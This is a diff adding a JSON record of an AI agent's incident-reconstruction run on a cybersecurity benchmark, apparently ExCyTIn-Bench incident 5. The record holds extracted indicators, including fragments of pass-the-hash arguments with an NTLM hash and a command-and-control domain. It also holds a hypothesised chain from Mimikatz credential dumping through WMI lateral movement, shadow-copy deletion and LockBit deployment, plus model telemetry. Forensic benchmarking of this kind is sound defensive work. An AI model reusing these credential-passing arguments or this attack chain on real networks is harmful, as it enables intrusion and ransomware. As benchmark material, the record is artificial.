+              "E0370",
+              "E0228",
+              "E0318",
+              "E0235",
+              "E0367"
+            ],
+            "count": 5
+          },
+          {
+            "value": "/set",
+            "evidence_ids": [
+              "E0370",
+              "E0228",
+              "E0318",
+              "E0235",
+              "E0367"
+            ],
+            "count": 5
+          },
+          {
+            "value": "//vnevado-jumpv",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0144",
+              "E0162"
+            ],
+            "count": 4
+          },
+          {
+            "value": "//vnevado-jump",
+            "evidence_ids": [
+              "E0180"
+            ],
+            "count": 1
+          }
+        ],
+        "endpoints": [
+          {
+            "value": "//vectorsandarrows.com",
+            "evidence_ids": [
+              "E0289",
+              "E0370",
+              "E0299",
+              "E0228",
+              "E0318",
+              "E0351",
+              "E0235",
+              "E0352"
+            ],
+            "count": 10
+          },
+          {
+            "value": "/domain:vnevado.alpineskihouse.co",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0196",
+              "E0180",
+              "E0199",
+              "E0144",
+              "E0162"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/run:..",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0196",
+              "E0180",
+              "E0199",
+              "E0144",
+              "E0162"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/user:fk8mq",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0196",
+              "E0180",
+              "E0199",
+              "E0144",
+              "E0162"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/ntlm:96def1a633fc6790124d5f8fe21cc72b",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0196",
+              "E0180",
+              "E0199",
+              "E0162"
+            ],
+            "count": 6
+          },
+          {
+            "value": "/all",
+            "evidence_ids": [
+              "E0370",
+              "E0228",
+              "E0318",
+              "E0235",
+              "E0367"
+            ],
+            "count": 5
+          },
+          {
+            "value": "/set",
+            "evidence_ids": [
+              "E0370",
+              "E0228",
+              "E0318",
+              "E0235",
+              "E0367"
+            ],
+            "count": 5
+          },
+          {
+            "value": "//vnevado-jumpv",
+            "evidence_ids": [
+              "E0188",
+              "E0157",
+              "E0144",
+              "E0162"
+            ],
+            "count": 4
+          },
+          {
+            "value": "//vnevado-jump",
+            "evidence_ids": [
+              "E0180"
+            ],
+            "count": 1
+          },
+          {
+            "value": "/domain:vnevado.a",
+            "evidence_ids": [
+              "E0188"
+            ],
+            "count": 1
+          },
+          {
+            "value": "/ntlm:",
+            "evidence_ids": [
+              "E0144"
+            ],
+            "count": 1
+          },
+          {
+            "value": "/ntlm:96def1a633fc6790124d5f8f",
+            "evidence_ids": [
+              "E0157"
+            ],
+            "count": 1
+          }
+        ],
+        "syscalls": []
+      },
+      "timeline": [
+        {
+          "evidence_id": "E0196",
+          "timestamp": "2024-06-20 09:05:46.773866+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0199",
+          "timestamp": "2024-06-20 09:07:09.467366+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0212",
+          "timestamp": "2024-06-20 09:07:40.632775+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0217",
+          "timestamp": "2024-06-20 09:10:44.182747+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0219",
+          "timestamp": "2024-06-20 09:10:44.182747+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0221",
+          "timestamp": "2024-06-20 09:10:44.244332+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0223",
+          "timestamp": "2024-06-20 09:10:44.244332+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0228",
+          "timestamp": "2024-06-20 09:10:48.107793+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0235",
+          "timestamp": "2024-06-20 09:10:49.057736+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0258",
+          "timestamp": "2024-06-20 09:10:52.026181+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0267",
+          "timestamp": "2024-06-20 09:10:52.982339+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0289",
+          "timestamp": "2024-06-20 09:10:59.789757+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0299",
+          "timestamp": "2024-06-20 09:11:02.633880+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0318",
+          "timestamp": "2024-06-20 09:29:38.771151+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0335",
+          "timestamp": "2024-06-20 09:29:42.634113+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0351",
+          "timestamp": "2024-06-20 09:29:51.087793+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0352",
+          "timestamp": "2024-06-20 09:29:51.087793+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0367",
+          "timestamp": "2024-06-20 09:31:59.640474+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0370",
+          "timestamp": "2024-06-20 09:32:00.333367+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0389",
+          "timestamp": "2024-06-20 09:32:05.060115+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0405",
+          "timestamp": "2024-06-20 09:32:14.128549+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0406",
+          "timestamp": "2024-06-20 09:32:19.589047+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0425",
+          "timestamp": "2024-06-20 09:34:37.973758+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0431",
+          "timestamp": "2024-06-20 09:35:41.444902+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        }
+      ],
+      "hypothesis_memory": [
+        {
+          "step_id": "S1",
+          "claim": "Execute unknown malware on vnevado-win10v",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0120"
+          ]
+        },
+        {
+          "step_id": "S2",
+          "claim": "Dump credentials using Mimikatz on vnevado-win10v",
+          "status": "supported",
+          "evidence_ids": [
+            "E0130",
+            "E0140"
+          ]
+        },
+        {
+          "step_id": "S3",
+          "claim": "Perform Pass-the-Hash attack to vnevado-jumpv",
+          "status": "supported",
+          "evidence_ids": [
+            "E0144",
+            "E0157",
+            "E0162",
+            "E0180",
+            "E0188",
+            "E0196",
+            "E0199"
+          ]
+        },
+        {
+          "step_id": "S4",
+          "claim": "Launch remote command via PsExec",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0212"
+          ]
+        },
+        {
+          "step_id": "S5",
+          "claim": "Lateral movement via WMI to vnevado-win10s",
+          "status": "supported",
+          "evidence_ids": [
+            "E0228",
+            "E0258"
+          ]
+        },
+        {
+          "step_id": "S6",
+          "claim": "Disable recovery on vnevado-win10s",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0228"
+          ]
+        },
+        {
+          "step_id": "S7",
+          "claim": "Delete shadow copies on vnevado-win10s",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0228"
+          ]
+        },
+        {
+          "step_id": "S8",
+          "claim": "Download payload from C2 on vnevado-win10s",
+          "status": "supported",
+          "evidence_ids": [
+            "E0228",
+            "E0289"
+          ]
+        },
+        {
+          "step_id": "S9",
+          "claim": "Lateral movement via WMI to vnevado-win10r",
+          "status": "supported",
+          "evidence_ids": [
+            "E0235",
+            "E0267"
+          ]
+        },
+        {
+          "step_id": "S10",
+          "claim": "Disable recovery on vnevado-win10r",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0235"
+          ]
+        },
+        {
+          "step_id": "S11",
+          "claim": "Delete shadow copies on vnevado-win10r",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0235"
+          ]
+        },
+        {
+          "step_id": "S12",
+          "claim": "Download payload from C2 on vnevado-win10r",
+          "status": "supported",
+          "evidence_ids": [
+            "E0235",
+            "E0299"
+          ]
+        },
+        {
+          "step_id": "S13",
+          "claim": "Lateral movement via WMI to vnevado-win11t",
+          "status": "supported",
+          "evidence_ids": [
+            "E0318",
+            "E0335"
+          ]
+        },
+        {
+          "step_id": "S14",
+          "claim": "Disable recovery on vnevado-win11t",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0318"
+          ]
+        },
+        {
+          "step_id": "S15",
+          "claim": "Delete shadow copies on vnevado-win11t",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0318"
+          ]
+        },
+        {
+          "step_id": "S16",
+          "claim": "Download payload from C2 on vnevado-win11t",
+          "status": "supported",
+          "evidence_ids": [
+            "E0318",
+            "E0351"
+          ]
+        },
+        {
+          "step_id": "S17",
+          "claim": "Lateral movement via WMI to vnevado-win11u",
+          "status": "supported",
+          "evidence_ids": [
+            "E0370",
+            "E0389",
+            "E0367"
+          ]
+        },
+        {
+          "step_id": "S18",
+          "claim": "Disable recovery on vnevado-win11u",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0370"
+          ]
+        },
+        {
+          "step_id": "S19",
+          "claim": "Delete shadow copies on vnevado-win11u",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0370"
+          ]
+        },
+        {
+          "step_id": "S20",
+          "claim": "Download payload from C2 on vnevado-win11u",
+          "status": "supported",
+          "evidence_ids": [
+            "E0370",
+            "E0405"
+          ]
+        },
+        {
+          "step_id": "S21",
+          "claim": "Deploy LockBit ransomware on vnevado-win11u",
+          "status": "supported",
+          "evidence_ids": [
+            "E0221",
+            "E0223",
+            "E0406"
+          ]
+        },
+        {
+          "step_id": "S22",
+          "claim": "Deploy LockBit ransomware on vnevado-win11t",
+          "status": "supported",
+          "evidence_ids": [
+            "E0217",
+            "E0219",
+            "E0425"
+          ]
+        }
+      ],
+      "open_questions": [
+        "Look for corroborating evidence for S1: Execute unknown malware on vnevado-win10v",
+        "Look for corroborating evidence for S4: Launch remote command via PsExec",
+        "Look for corroborating evidence for S6: Disable recovery on vnevado-win10s",
+        "Look for corroborating evidence for S7: Delete shadow copies on vnevado-win10s",
+        "Look for corroborating evidence for S10: Disable recovery on vnevado-win10r",
+        "Look for corroborating evidence for S11: Delete shadow copies on vnevado-win10r",
+        "Look for corroborating evidence for S14: Disable recovery on vnevado-win11t",
+        "Look for corroborating evidence for S15: Delete shadow copies on vnevado-win11t",
+        "Look for corroborating evidence for S18: Disable recovery on vnevado-win11u",
+        "Look for corroborating evidence for S19: Delete shadow copies on vnevado-win11u"
+      ]
+    },
+    "grounding_check": true,
+    "grounding_check_note": {
+      "enabled": true,
+      "observed_evidence_count": 32,
+      "removed_step_ids": [],
+      "removed_step_count": 0,
+      "removed_edge_count": 0,
+      "filtered_evidence_count": 0
+    },
+    "retrieval_kernel": "ECRAG",
+    "planner": "llm",
+    "provider": "kimi",
+    "model": "qwen3.8-27b",
+    "temperature": 0.0,
+    "num_predict": 16384,
+    "max_tokens": 16384,
+    "num_ctx": 40960,
+    "thinking": "disabled",
+    "reasoning_effort": null,
+    "response_format": "{\"type\": \"json_object\"}",
+    "system_wrapper": "You are a cybersecurity analyst. Return only the requested JSON object.",
+    "system_wrapper_present": true,
+    "model_digest": null,
+    "model_quant": null,
+    "prompt_token": 23421,
+    "output_token": 7669,
+    "prompt_tokens_total": 100792,
+    "output_tokens_total": 14133,
+    "total_tokens_total": 114925,
+    "prompt_tokens_max": 23421,
+    "output_tokens_max": 7669,
+    "prompt_tokens_last": 23421,
+    "output_tokens_last": 7669,
+    "finish_reason": "stop",
+    "finish_reasons": [
+      "stop",
+      "stop",
+      "stop",
+      "stop",
+      "stop",
+      "stop"
+    ],
+    "model_call_telemetry": [
+      {
+        "provider": "kimi",
+        "model": "qwen3.8-27b",
+        "response_model": "qwen3.8-27b",
+        "num_predict": 16384,
+        "max_tokens": 16384,
+        "num_ctx": 40960,
+        "thinking": "disabled",
+        "reasoning_effort": null,
+        "response_format": "{\"type\": \"json_object\"}",
+        "system_wrapper": "You are a cybersecurity analyst. Return only the requested JSON object.",
+        "system_wrapper_present": true,
+        "model_digest": null,
+        "model_quant": null,
+        "model_parameter_size": null,
+        "model_family": null,
+        "prompt_tokens": 4318,
+        "output_tokens": 108,
+        "total_tokens": 4426,
+        "finish_reason": "stop",
+        "prompt_chars": 18745,
+        "output_chars": 472
+      },
+      {
+        "provider": "kimi",
+        "model": "qwen3.8-27b",
+        "response_model": "qwen3.8-27b",
+        "num_predict": 16384,
+        "max_tokens": 16384,
+        "num_ctx": 40960,
+        "thinking": "disabled",
+        "reasoning_effort": null,
+        "response_format": "{\"type\": \"json_object\"}",
+        "system_wrapper": "You are a cybersecurity analyst. Return only the requested JSON object.",
+        "system_wrapper_present": true,
+        "model_digest": null,
+        "model_quant": null,
+        "model_parameter_size": null,
+        "model_family": null,
+        "prompt_tokens": 21757,
+        "output_tokens": 184,
+        "total_tokens": 21941,
+        "finish_reason": "stop",
+        "prompt_chars": 64911,
+        "output_chars": 683
+      },
+      {
+        "provider": "kimi",
+        "model": "qwen3.8-27b",
+        "response_model": "qwen3.8-27b",
+        "num_predict": 16384,
+        "max_tokens": 16384,
+        "num_ctx": 40960,
+        "thinking": "disabled",
+        "reasoning_effort": null,
+        "response_format": "{\"type\": \"json_object\"}",
+        "system_wrapper": "You are a cybersecurity analyst. Return only the requested JSON object.",
+        "system_wrapper_present": true,
+        "model_digest": null,
+        "model_quant": null,
+        "model_parameter_size": null,
+        "model_family": null,
+        "prompt_tokens": 14023,
+        "output_tokens": 216,
+        "total_tokens": 14239,
+        "finish_reason": "stop",
+        "prompt_chars": 44257,
+        "output_chars": 745
+      },
+      {
+        "provider": "kimi",
+        "model": "qwen3.8-27b",
+        "response_model": "qwen3.8-27b",
+        "num_predict": 16384,
+        "max_tokens": 16384,
+        "num_ctx": 40960,
+        "thinking": "disabled",
+        "reasoning_effort": null,
+        "response_format": "{\"type\": \"json_object\"}",
+        "system_wrapper": "You are a cybersecurity analyst. Return only the requested JSON object.",
+        "system_wrapper_present": true,
+        "model_digest": null,
+        "model_quant": null,
+        "model_parameter_size": null,
+        "model_family": null,
+        "prompt_tokens": 14643,
+        "output_tokens": 409,
+        "total_tokens": 15052,
+        "finish_reason": "stop",
+        "prompt_chars": 44728,
+        "output_chars": 1050
+      },
+      {
+        "provider": "kimi",
+        "model": "qwen3.8-27b",
+        "response_model": "qwen3.8-27b",
+        "num_predict": 16384,
+        "max_tokens": 16384,
+        "num_ctx": 40960,
+        "thinking": "disabled",
+        "reasoning_effort": null,
+        "response_format": "{\"type\": \"json_object\"}",
+        "system_wrapper": "You are a cybersecurity analyst. Return only the requested JSON object.",
+        "system_wrapper_present": true,
+        "model_digest": null,
+        "model_quant": null,
+        "model_parameter_size": null,
+        "model_family": null,
+        "prompt_tokens": 22630,
+        "output_tokens": 5547,
+        "total_tokens": 28177,
+        "finish_reason": "stop",
+        "prompt_chars": 66723,
+        "output_chars": 18223
+      },
+      {
+        "provider": "kimi",
+        "model": "qwen3.8-27b",
+        "response_model": "qwen3.8-27b",
+        "num_predict": 16384,
+        "max_tokens": 16384,
+        "num_ctx": 40960,
+        "thinking": "disabled",
+        "reasoning_effort": null,
+        "response_format": "{\"type\": \"json_object\"}",
+        "system_wrapper": "You are a cybersecurity analyst. Return only the requested JSON object.",
+        "system_wrapper_present": true,
+        "model_digest": null,
+        "model_quant": null,
+        "model_parameter_size": null,
+        "model_family": null,
+        "prompt_tokens": 23421,
+        "output_tokens": 7669,
+        "total_tokens": 31090,
+        "finish_reason": "stop",
+        "prompt_chars": 71012,
+        "output_chars": 25316
+      }
+    ],
+    "max_turns": 15,
+    "turns_used": 5,
+    "actual_turn_count": 5,
+    "turn_event_count": 5,
+    "query_count": 4,
+    "observed_evidence_count": 32,
+    "action_type_counts": {
+      "query_evidence": 1,
+      "inspect_evidence": 3,
+      "submit": 1
+    },
+    "model_call_count": 6,
+    "model_call_phase_counts": {
+      "controller": 5,
+      "reflection": 1
+    },
+    "controller_call_count": 5,
+    "json_repair_call_count": 0,
+    "json_repair_success_count": 0,
+    "json_repair_event_count": 0,
+    "json_repair_attempts": 0,
+    "json_repair_success": false,
+    "json_salvage_count": 0,
+    "json_repair_events": [],
+    "reflection_call_count": 1,
+    "synthesis_call_count": 0,
+    "forced_synthesis_call_count": 0,
+    "synthesis_fallback_count": 0,
+    "synthesis_success": false,
+    "synthesis_success_count": 0,
+    "synthesis_events": [],
+    "termination_reason": "submit",
+    "give_up": false,
+    "early_stop_triggered": false,
+    "early_stop_count": 0,
+    "no_new_evidence_stop_count": 0,
+    "no_new_evidence_patience": 3,
+    "no_new_evidence_streak": 0,
+    "support_gate_attempt_count": 1,
+    "support_gate_block_count": 0,
+    "support_gate_repair_count": 0,
+    "support_gate_unresolved_count": 0,
+    "support_gate_repair_queries": [],
+    "support_gate_events": [
+      {
+        "turn": 5,
+        "blocked": false,
+        "repair_query": "support evidence repair corroborate weak single evidence for S1: Execute unknown malware on vnevado-win10v corroborate weak single evidence for S4: Launch remote command via PsExec attack chain ordering causal temporal evidence",
+        "missing_chain_with_observed_evidence": false,
+        "blocking_step_count": 0,
+        "blocking_steps": [],
+        "blocking_edge_count": 0,
+        "blocking_edges": [],
+        "weak_high_confidence_step_count": 10,
+        "weak_high_confidence_steps": [
+          {
+            "step_id": "S1",
+            "order": 1,
+            "claim": "Execute unknown malware on vnevado-win10v",
+            "support_status": "weak_single_evidence",
+            "supporting_evidence": [
+              "E0120"
+            ],
+            "unobserved_evidence": []
+          },
+          {
+            "step_id": "S4",
+            "order": 4,
+            "claim": "Launch remote command via PsExec",
+            "support_status": "weak_single_evidence",
+            "supporting_evidence": [
+              "E0212"
+            ],
+            "unobserved_evidence": []
+          },
+          {
+            "step_id": "S5",
+            "order": 5,
+            "claim": "Disable recovery on vnevado-win10s",
+            "support_status": "weak_single_evidence",
+            "supporting_evidence": [
+              "E0228"
+            ],
+            "unobserved_evidence": []
+          },
+          {
+            "step_id": "S6",
+            "order": 6,
+            "claim": "Delete shadow copies on vnevado-win10s",
+            "support_status": "weak_single_evidence",
+            "supporting_evidence": [
+              "E0228"
+            ],
+            "unobserved_evidence": []
+          },
+          {
+            "step_id": "S8",
+            "order": 8,
+            "claim": "Disable recovery on vnevado-win10r",
+            "support_status": "weak_single_evidence",
+            "supporting_evidence": [
+              "E0235"
+            ],
+            "unobserved_evidence": []
+          },
+          {
+            "step_id": "S9",
+            "order": 9,
+            "claim": "Delete shadow copies on vnevado-win10r",
+            "support_status": "weak_single_evidence",
+            "supporting_evidence": [
+              "E0235"
+            ],
+            "unobserved_evidence": []
+          },
+          {
+            "step_id": "S11",
+            "order": 11,
+            "claim": "Disable recovery on vnevado-win11t",
+            "support_status": "weak_single_evidence",
+            "supporting_evidence": [
+              "E0318"
+            ],
+            "unobserved_evidence": []
+          },
+          {
+            "step_id": "S12",
+            "order": 12,
+            "claim": "Delete shadow copies on vnevado-win11t",
+            "support_status": "weak_single_evidence",
+            "supporting_evidence": [
+              "E0318"
+            ],
+            "unobserved_evidence": []
+          },
+          {
+            "step_id": "S14",
+            "order": 14,
+            "claim": "Disable recovery on vnevado-win11u",
+            "support_status": "weak_single_evidence",
+            "supporting_evidence": [
+              "E0370"
+            ],
+            "unobserved_evidence": []
+          },
+          {
+            "step_id": "S15",
+            "order": 15,
+            "claim": "Delete shadow copies on vnevado-win11u",
+            "support_status": "weak_single_evidence",
+            "supporting_evidence": [
+              "E0370"
+            ],
+            "unobserved_evidence": []
+          }
+        ],
+        "audit": {
+          "observed_evidence_count": 32,
+          "chain_status": "has_chain",
+          "missing_chain_with_observed_evidence": false,
+          "cited_observed_evidence_count": 25,
+          "unused_observed_evidence_count": 7,
+          "steps": [
+            {
+              "step_id": "S1",
+              "order": 1,
+              "claim": "Execute unknown malware on vnevado-win10v",
+              "support_status": "weak_single_evidence",
+              "supporting_evidence": [
+                "E0120"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S2",
+              "order": 2,
+              "claim": "Dump credentials using Mimikatz on vnevado-win10v",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0130",
+                "E0140"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S3",
+              "order": 3,
+              "claim": "Perform Pass-the-Hash attack to vnevado-jumpv",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0144",
+                "E0157",
+                "E0162",
+                "E0180",
+                "E0188",
+                "E0196",
+                "E0199"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S4",
+              "order": 4,
+              "claim": "Launch remote command via PsExec",
+              "support_status": "weak_single_evidence",
+              "supporting_evidence": [
+                "E0212"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S5",
+              "order": 5,
+              "claim": "Disable recovery on vnevado-win10s",
+              "support_status": "weak_single_evidence",
+              "supporting_evidence": [
+                "E0228"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S6",
+              "order": 6,
+              "claim": "Delete shadow copies on vnevado-win10s",
+              "support_status": "weak_single_evidence",
+              "supporting_evidence": [
+                "E0228"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S7",
+              "order": 7,
+              "claim": "Download payload from C2 on vnevado-win10s",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0228",
+                "E0289"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S8",
+              "order": 8,
+              "claim": "Disable recovery on vnevado-win10r",
+              "support_status": "weak_single_evidence",
+              "supporting_evidence": [
+                "E0235"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S9",
+              "order": 9,
+              "claim": "Delete shadow copies on vnevado-win10r",
+              "support_status": "weak_single_evidence",
+              "supporting_evidence": [
+                "E0235"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S10",
+              "order": 10,
+              "claim": "Download payload from C2 on vnevado-win10r",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0235",
+                "E0299"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S11",
+              "order": 11,
+              "claim": "Disable recovery on vnevado-win11t",
+              "support_status": "weak_single_evidence",
+              "supporting_evidence": [
+                "E0318"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S12",
+              "order": 12,
+              "claim": "Delete shadow copies on vnevado-win11t",
+              "support_status": "weak_single_evidence",
+              "supporting_evidence": [
+                "E0318"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S13",
+              "order": 13,
+              "claim": "Download payload from C2 on vnevado-win11t",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0318",
+                "E0351"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S14",
+              "order": 14,
+              "claim": "Disable recovery on vnevado-win11u",
+              "support_status": "weak_single_evidence",
+              "supporting_evidence": [
+                "E0370"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S15",
+              "order": 15,
+              "claim": "Delete shadow copies on vnevado-win11u",
+              "support_status": "weak_single_evidence",
+              "supporting_evidence": [
+                "E0370"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S16",
+              "order": 16,
+              "claim": "Download payload from C2 on vnevado-win11u",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0370",
+                "E0405"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S17",
+              "order": 17,
+              "claim": "Deploy LockBit ransomware on vnevado-win11u",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0221",
+                "E0223",
+                "E0406"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "step_id": "S18",
+              "order": 18,
+              "claim": "Deploy LockBit ransomware on vnevado-win11t",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0217",
+                "E0219",
+                "E0425"
+              ],
+              "unobserved_evidence": []
+            }
+          ],
+          "edges": [
+            {
+              "source": "S1",
+              "target": "S2",
+              "relation": "temporal_after",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0120",
+                "E0130"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S2",
+              "target": "S3",
+              "relation": "enables",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0130",
+                "E0144"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S3",
+              "target": "S4",
+              "relation": "temporal_after",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0144",
+                "E0212"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S4",
+              "target": "S5",
+              "relation": "enables",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0212",
+                "E0228"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S5",
+              "target": "S6",
+              "relation": "same_session_sequence",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0228"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S6",
+              "target": "S7",
+              "relation": "same_session_sequence",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0228"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S7",
+              "target": "S8",
+              "relation": "temporal_after",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0228",
+                "E0235"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S8",
+              "target": "S9",
+              "relation": "same_session_sequence",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0235"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S9",
+              "target": "S10",
+              "relation": "same_session_sequence",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0235"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S10",
+              "target": "S11",
+              "relation": "temporal_after",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0235",
+                "E0318"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S11",
+              "target": "S12",
+              "relation": "same_session_sequence",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0318"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S12",
+              "target": "S13",
+              "relation": "same_session_sequence",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0318"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S13",
+              "target": "S14",
+              "relation": "temporal_after",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0318",
+                "E0370"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S14",
+              "target": "S15",
+              "relation": "same_session_sequence",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0370"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S15",
+              "target": "S16",
+              "relation": "same_session_sequence",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0370"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S16",
+              "target": "S17",
+              "relation": "enables",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0370",
+                "E0221"
+              ],
+              "unobserved_evidence": []
+            },
+            {
+              "source": "S17",
+              "target": "S18",
+              "relation": "temporal_after",
+              "support_status": "supported",
+              "supporting_evidence": [
+                "E0221",
+                "E0217"
+              ],
+              "unobserved_evidence": []
+            }
+          ],
+          "unsupported_step_count": 0
+        }
+      }
+    ],
+    "top_k_per_query": 32,
+    "unobserved_explicit_id_request_count": 0,
+    "blocked_unobserved_explicit_id_count": 0,
+    "empty_result_fallback_count": 0,
+    "empty_result_fallback_success_count": 0,
+    "prompt_profile": "visible_anchor",
+    "benchmark_case_id": "excytin-incident-5.raw-sampled",
+    "incident_id": "excytin-incident-5.raw-sampled",
+    "dataset": "excytin",
+    "source_dataset": "ExCyTIn-Bench/SecRL",
+    "source_incident_id": "incident_5",
+    "native_profile": "raw-sampled",
+    "noise_tier": "raw",
+    "length_bucket": "L",
+    "length_bucket_label": "long",
+    "step_unit": "alert-node",
+    "retrieval_note": {
+      "mode": "agentic_observed_evidence",
+      "retrieval_kernel": "ECRAG",
+      "selected_evidence_ids": [
+        "E0389",
+        "E0221",
+        "E0289",
+        "E0188",
+        "E0370",
+        "E0157",
